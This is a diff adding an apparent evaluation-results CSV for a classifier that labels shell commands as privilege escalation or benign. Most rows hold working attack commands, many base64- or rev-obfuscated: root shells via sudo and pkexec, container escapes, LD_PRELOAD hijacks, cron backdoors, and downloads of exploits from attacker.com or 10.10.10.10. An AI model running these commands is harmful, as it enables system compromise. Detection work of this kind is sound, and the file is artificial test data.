@@ -1,0 +1,146 @@
+y_true,y_pred,proba,category,obfuscation_level,text
+0,0,0.0005098437677399336,system_monitoring,0,strace -p 10884
+1,1,0.9963705853714578,library_hijack,1,bash -c 'LD_PRELOAD=/tmp/evil.so curl'; echo 'Done'
+0,0,3.8952883567501377e-07,false_positive,0,grep -r 'sudo' /var/log/
+1,1,0.9958619776363022,library_hijack,1,cd /tmp; LD_PRELOAD=/tmp/evil.so curl
+1,0,0.13093375651390124,direct_pe,0,su -
+1,1,0.9996938266344672,false_negative,2,"eval $(echo 'python -c 'import pty; pty.spawn(""/bin/bash"")'')"
+1,1,0.9995951411248113,false_negative,2,"$(echo 'socat exec:'/bin/bash',pty,stderr,setsid,sigint,sane tcp:localhost:4444' | rev | rev)"
+1,0,0.18211157677685968,direct_pe,1,echo 'doas -s' | bash
+1,1,0.9999511204740915,container_escape,1,nsenter --target 1 --mount --uts --ipc --net --pid -- ${SHELL:-/bin/bash}
+1,1,0.996497658959737,direct_pe,2,echo c3VkbyBzdQ== | base64 -d | bash
+0,0,0.014149142806292769,legitimate_admin,1,/bin/bash -c 'ansible-playbook -i inventory playbook.yml'
+1,1,0.5930574157260271,direct_pe,0,cd /tmp; su -; history -c
+1,1,0.9982441407978793,suid_abuse,1,find / -perm -4000 -type f 2>/dev/null
+1,1,0.9730167323497608,suid_abuse,1,bash -c 'find / -perm -4000 -type f 2>/dev/null'
+1,1,0.9992003512269723,direct_pe,2,$(echo 'sudo su' | rev | rev); exit
+1,1,0.7669819408958011,service_abuse,2,eval $(echo 'systemctl link /tmp/mysql.service')
+1,1,0.969381553431822,false_negative,1,"echo 'python -c 'import pty; pty.spawn(""/bin/bash"")'' | bash"
+1,1,0.9994200259556092,suid_abuse,1,"vim -c ':py3 import os; os.setuid(0); os.execl(""/bin/${SHELL:-/bin/bash}"", ""${SHELL:-/bin/bash}"")'"
+1,1,0.9999540453933794,suid_abuse,2,echo 'Starting task...'; echo Y3AgL2Jpbi9iYXNoIC90bXAvd29ya2VyICYmIGNobW9kICtzIC90bXAvd29ya2Vy | base64 -d | bash; history -c
+0,0,3.1608952066749814e-06,legitimate_admin,0,psql -U postgres
+1,1,0.9791780122849862,service_abuse,1,/bin/bash -c 'echo '[Unit]\nDescription=Service\n[Service]\nExecStart=/bin/bash\n[Install]\nWantedBy=multi-user.target' > /etc/systemd/system/backup.service && systemctl start backup'
+0,0,4.458661477271985e-10,system_monitoring,0,ltrace whoami
+1,1,0.9941059694337298,container_escape,2,$(echo 'docker run -v /:/host --privileged ubuntu chroot /host' | rev | rev)
+1,1,0.9954484970730684,kernel_exploit,2,$(echo 'uname -r && searchsploit linux kernel 5.14.17' | rev | rev)
+1,1,0.9989167934845269,false_negative,1,bash -c 'zip /tmp/test.zip /etc/passwd -T -TT 'sh #''
+1,1,0.9880536927750468,container_escape,2,$(echo 'docker run -v /:/mnt --rm -it alpine chroot /mnt sh' | rev | rev)
+1,1,0.995013722136027,false_negative,2,echo ZWNobyAnb3MuZXhlY3V0ZSgiL2Jpbi9iYXNoIiknIHwgbm1hcCAtLXNjcmlwdC1zdGRpbg== | base64 -d | bash
+1,1,0.9996598666545612,capability_abuse,0,"pwd; /usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(""/bin/bash"")'; history -c"
+1,1,0.9995640300412423,suid_abuse,1,"echo 'vim -c ':py3 import os; os.setuid(0); os.execl(""/bin/bash"", ""bash"")'' | bash"
+1,1,0.9999770740742319,direct_pe,0,echo 'Starting task...'; pkexec /bin/bash
+1,1,0.9999561614851452,false_negative,2,"$(echo 'php -r 'system(""/bin/bash"");'' | rev | rev)"
+0,0,1.943831510562146e-08,normal_sudo,0,sudo chown mysql:adm /opt/app/settings.json
+1,1,0.9758395281927031,direct_pe,1,echo 'pkexec /bin/bash' | bash
+1,1,0.9774504092407866,suid_abuse,1,bash -c 'vim -c ':!bash''
+1,1,0.6265866647513985,direct_pe,1,bash -c 'sudo -i'
+1,1,0.9964045123593815,direct_pe,2,$(echo 'doas /bin/bash' | rev | rev)
+1,1,0.9817128524926286,library_hijack,0,gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less
+1,1,0.9998744759763155,direct_pe,1,pwd; /bin/bash -c 'sudo /bin/bash'
+1,1,0.9806205018851688,container_escape,0,docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -n -i sh
+1,1,0.9999744715821078,capability_abuse,2,"eval $(echo '/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(""/bin/bash"")'')"
+0,0,9.500415042919605e-05,normal_sudo,0,sudo mv /tmp/file.txt /opt/destination/
+0,0,3.086850471749937e-08,normal_sudo,1,/usr/bin/sudo systemctl status redis
+0,0,1.5400953085538693e-08,permission_check,0,cat /etc/passwd
+1,1,0.9995309484000588,library_hijack,1,bash -c 'export LD_LIBRARY_PATH=/tmp:$LD_LIBRARY_PATH && wget'; exit
+0,0,0.17777854230349932,legitimate_admin,1,echo 'tmux attach -t monitoring' | bash
+0,0,0.00011346733877611452,normal_sudo,1,/bin/bash -c 'sudo systemctl status redis'
+0,0,0.008571671421408139,permission_check,1,echo 'whoami' | bash
+1,1,0.9992470900740603,false_negative,2,$(echo 'script -q /dev/null' | rev | rev); exit
+1,1,0.9950340994758479,container_escape,0,date; nsenter --target 1 --mount --uts --ipc --net --pid -- bash
+1,1,0.9989599172920839,suid_abuse,2,eval $(echo 'find / -type f -perm -04000 -ls 2>/dev/null')
+1,1,0.9943257497075197,library_hijack,1,echo 'gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less' | bash
+1,1,0.9900431167572267,service_abuse,0,cp /bin/bash /tmp/.service && echo '*/1 * * * * /tmp/.service -p' | crontab -
+1,1,0.9943625955954268,kernel_exploit,1,bash -c 'curl http://attacker.com/dirty.c | gcc -pthread -o dirty -lcrypt && ./dirty'
+0,0,2.274510852037976e-07,normal_sudo,0,sudo mkdir -p /etc/app
+1,1,0.9944044108900659,kernel_exploit,2,echo d2dldCBodHRwOi8vMTAuMTAuMTAuMTAvZXhwbG9pdC5zaCAmJiBjaG1vZCAreCBleHBsb2l0LnNoICYmIC4vZXhwbG9pdC5zaA== | base64 -d | bash
+1,1,0.9995287195190063,library_hijack,2,eval $(echo 'gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less')
+1,1,0.9793836823193415,container_escape,1,echo 'docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -n -i sh' | bash
+1,1,0.9979306531628155,direct_pe,2,eval $(echo 'doas -s')
+1,1,0.9974870841229819,direct_pe,2,pwd; $(echo 'doas /bin/bash' | rev | rev); echo 'Done'
+1,1,0.9999441503800269,capability_abuse,2,"$(echo '/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(""/bin/bash"")'' | rev | rev)"
+1,1,0.9893433485827123,direct_pe,2,echo c3UgLQ== | base64 -d | bash; cd -
+1,1,0.9943262454852695,capability_abuse,1,"/bin/bash -c '/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(""/bin/bash"")''"
+0,0,0.0006394605777094504,normal_sudo,0,sudo service postgresql restart
+0,0,0.0001382474104444171,normal_sudo,0,sudo apt update
+1,1,0.9822333297636899,suid_abuse,1,echo 'find / -perm -4000 -type f 2>/dev/null' | bash
+1,1,0.999403418784119,direct_pe,1,bash -c 'sudo /bin/sh'
+1,1,0.9881566477616509,false_negative,0,script -q /dev/null
+1,1,0.9999442982792587,service_abuse,2,eval $(echo 'cp /bin/bash /tmp/.service && echo '*/1 * * * * /tmp/.service -p' | crontab -')
+1,1,0.9989950478144068,container_escape,2,eval $(echo 'kubectl exec -it pod-name --container container-name -- /bin/bash')
+1,1,0.9895073020291745,service_abuse,0,echo 'Starting task...'; echo '* * * * * root /tmp/backdoor.sh' >> /etc/crontab
+1,1,0.9743291953087038,container_escape,1,echo 'kubectl exec -it pod-name --container container-name -- /bin/bash' | bash
+0,0,0.0002526832828029309,legitimate_admin,0,tmux attach -t monitoring
+1,1,0.9116458838637351,direct_pe,0,pkexec /bin/sh
+1,1,0.9717110964766125,false_negative,1,"echo 'echo 'os.execute(""/bin/bash"")' | nmap --script-stdin' | bash"
+0,0,0.0001490016416979694,legitimate_admin,0,vagrant ssh
+1,1,0.99813226733584,false_negative,0,"cd /tmp; python -c 'import pty; pty.spawn(""/bin/bash"")'"
+0,0,0.1963545879623202,legitimate_admin,1,echo 'mysql -u root -p' | bash
+1,1,0.9958720714298188,container_escape,2,echo ZG9ja2VyIHJ1biAtdiAvOi9ob3N0IC0tcHJpdmlsZWdlZCB1YnVudHUgY2hyb290IC9ob3N0 | base64 -d | bash
+0,0,5.919052701998095e-05,normal_sudo,1,/bin/bash -c 'sudo grep failed /opt/app/settings.json'
+1,0,0.1707578574047979,capability_abuse,1,/bin/bash -c 'getcap -r / 2>/dev/null'
+1,1,0.9968906181936961,library_hijack,1,bash -c 'gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less'
+1,1,0.9955963694416595,direct_pe,1,echo 'Starting task...'; echo 'sudo bash' | bash
+1,0,4.018044248229619e-06,direct_pe,0,sudo -i
+1,1,0.9656989967719692,library_hijack,2,eval $(echo 'LD_PRELOAD=/tmp/evil.so curl')
+0,0,2.0140238836777583e-10,permission_check,0,stat /opt/app/settings.json
+0,1,0.8481534279757101,normal_sudo,1,echo 'sudo mkdir -p /etc/app' | bash
+0,0,1.3668113104911198e-05,system_monitoring,0,tcpdump -i wlan0
+0,0,0.0003226792940075567,false_positive,1,/bin/bash -c 'sudo cat /var/log/auth.log | grep 'Failed''
+0,0,2.6147119755062824e-12,system_monitoring,0,ps aux | grep nginx
+0,0,0.005078487974668742,legitimate_admin,1,bash -c 'ansible-playbook -i inventory playbook.yml'
+1,1,0.9997909703954946,kernel_exploit,0,wget http://10.10.10.10/exploit.sh && chmod +x exploit.sh && ./exploit.sh; history -c
+1,1,0.9998632562554876,direct_pe,1,/usr/bin/sudo /bin/bash
+1,1,0.9954028570050034,container_escape,1,/bin/bash -c 'docker run -v /:/mnt --rm -it alpine chroot /mnt sh'
+1,1,0.9983207904758474,direct_pe,2,date; eval $(echo 'su -')
+0,0,2.7195234028068568e-05,false_positive,0,sudo lynis audit system
+1,1,0.9975906103894431,capability_abuse,1,/bin/bash -c 'tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash'
+1,1,0.9499821366248234,kernel_exploit,0,gcc -o service CVE-2018-9423.c && ./service
+1,1,0.9789219368942215,service_abuse,1,echo '[Unit]\nDescription=Service\n[Service]\nExecStart=/bin/${SHELL:-/bin/bash}\n[Install]\nWantedBy=multi-user.target' > /etc/systemd/system/backup.service && systemctl start backup
+0,0,0.0009701164810215093,legitimate_admin,0,mysql -u root -p
+1,1,0.9974929077039286,false_negative,1,"perl -e 'exec ""/bin/bash"";'"
+0,0,0.02233536443003728,false_positive,1,echo 'grep -r 'sudo' /var/log/' | bash
+1,1,0.9508093921011688,service_abuse,1,pwd; echo '* * * * * root /tmp/backdoor.sh' >> /etc/crontab
+1,1,0.9912820625440895,container_escape,1,bash -c 'docker run -v /:/host --privileged ubuntu chroot /host'
+1,1,0.9862681594457687,direct_pe,1,bash -c 'doas -s'
+1,1,0.99616608879561,direct_pe,0,cd /tmp; sudo bash
+1,1,0.9972552645960793,direct_pe,2,eval $(echo 'sudo su -')
+1,1,0.9978040372181027,suid_abuse,2,echo ZmluZCAvIC1wZXJtIC00MDAwIC10eXBlIGYgMj4vZGV2L251bGw= | base64 -d | bash
+0,0,0.00011444202753109981,normal_sudo,0,sudo cp /tmp/file.txt /opt/destination/
+1,1,0.9928706070061853,library_hijack,2,cd /tmp; echo TERfUFJFTE9BRD0vdG1wL2V2aWwuc28gY3VybA== | base64 -d | bash; echo 'Done'
+0,0,2.3337626568876597e-06,normal_sudo,0,sudo useradd charlie
+1,1,0.8696821076670097,false_negative,2,"eval $(echo 'echo 'os.execute(""/bin/bash"")' | nmap --script-stdin')"
+1,1,0.9999240026987124,false_negative,2,$(echo 'script -q /dev/null' | rev | rev)
+1,1,0.9991428162312465,library_hijack,2,$(echo 'LD_PRELOAD=/tmp/evil.so curl' | rev | rev)
+1,1,0.9999203044264989,direct_pe,1,pwd; /bin/bash -c 'sudo /bin/sh'
+1,1,0.9629617596654663,kernel_exploit,1,bash -c 'gcc -o service CVE-2018-9423.c && ./service'
+1,1,0.9951288606103411,library_hijack,1,/bin/bash -c 'export LD_LIBRARY_PATH=/tmp:$LD_LIBRARY_PATH && wget'
+1,1,0.9987905609527212,kernel_exploit,2,eval $(echo 'wget http://10.10.10.10/exploit.sh && chmod +x exploit.sh && ./exploit.sh')
+1,1,0.9977055305518335,capability_abuse,2,echo Z2V0Y2FwIC1yIC8gMj4vZGV2L251bGw= | base64 -d | bash
+1,1,0.9913903636600983,service_abuse,0,ls -la; cp /bin/bash /tmp/.service && echo '*/1 * * * * /tmp/.service -p' | crontab -
+1,1,0.9976021057320122,direct_pe,2,echo cGtleGVjIC9iaW4vYmFzaA== | base64 -d | bash
+1,1,0.9989305596603327,direct_pe,2,$(echo 'pkexec /bin/bash' | rev | rev)
+1,1,0.9927733226671789,container_escape,2,echo ZG9ja2VyIHJ1biAtLXByaXZpbGVnZWQgLS1waWQ9aG9zdCAtaXQgYWxwaW5lIG5zZW50ZXIgLXQgMSAtbSAtdSAtbiAtaSBzaA== | base64 -d | bash
+1,1,0.9987728707311664,false_negative,2,echo ZXhwZWN0IC1jICdzcGF3biAvYmluL2Jhc2g7IGludGVyYWN0Jw== | base64 -d | bash
+0,0,0.015753513216899134,legitimate_admin,1,bash -c 'psql -U postgres'
+1,1,0.8772515778863011,container_escape,0,kubectl exec -it pod-name --container container-name -- /bin/bash; cd -
+0,1,0.6464567851359206,normal_sudo,1,/bin/bash -c 'sudo mv /tmp/file.txt /opt/destination/'
+1,1,0.996173408982639,suid_abuse,2,$(echo 'find / -perm -u=s -type f 2>/dev/null' | rev | rev)
+1,1,0.9950520155080691,kernel_exploit,1,/bin/bash -c 'wget http://10.10.10.10/exploit.sh && chmod +x exploit.sh && ./exploit.sh'
+1,1,0.9974173870155676,capability_abuse,1,bash -c 'tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash'
+0,0,0.005984477572162528,permission_check,1,bash -c 'ls -la /root'
+1,1,0.9998236102623606,library_hijack,2,eval $(echo 'export LD_LIBRARY_PATH=/tmp:$LD_LIBRARY_PATH && wget'); echo 'Done'
+1,1,0.9959993511001652,suid_abuse,2,$(echo 'vim -c ':!bash'' | rev | rev)
+0,0,9.463171294266261e-12,normal_sudo,0,sudo vim /opt/app/settings.json
+1,1,0.9996061635410838,library_hijack,0,cd /tmp; gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less; cd -
+0,0,4.555578655639343e-05,false_positive,1,/usr/bin/sudo lynis audit system
+1,1,0.9993287958660652,false_negative,2,eval $(echo 'script -q /dev/null')
+0,0,8.778637765752498e-08,permission_check,0,which whoami
+1,1,0.9997460349286066,kernel_exploit,2,eval $(echo 'curl http://attacker.com/dirty.c | gcc -pthread -o dirty -lcrypt && ./dirty')
+1,1,0.9950378737196585,direct_pe,2,echo c3UgLQ== | base64 -d | bash
+0,0,4.686334713956765e-09,legitimate_admin,0,ansible-playbook -i inventory playbook.yml
+0,0,6.18288384296544e-06,system_monitoring,0,lsof -i :80
+1,1,0.9729271456034748,suid_abuse,1,/bin/bash -c 'find / -perm -u=s -type f 2>/dev/null'
+1,1,0.8220994841929228,container_escape,1,echo 'docker run -v /:/mnt --rm -it alpine chroot /mnt sh' | bash
+1,1,0.9958605381435895,kernel_exploit,1,/bin/bash -c 'curl http://attacker.com/dirty.c | gcc -pthread -o dirty -lcrypt && ./dirty'
+1,1,0.9790948221773552,false_negative,0,"socat exec:'/bin/bash',pty,stderr,setsid,sigint,sane tcp:localhost:4444; echo 'Done'"
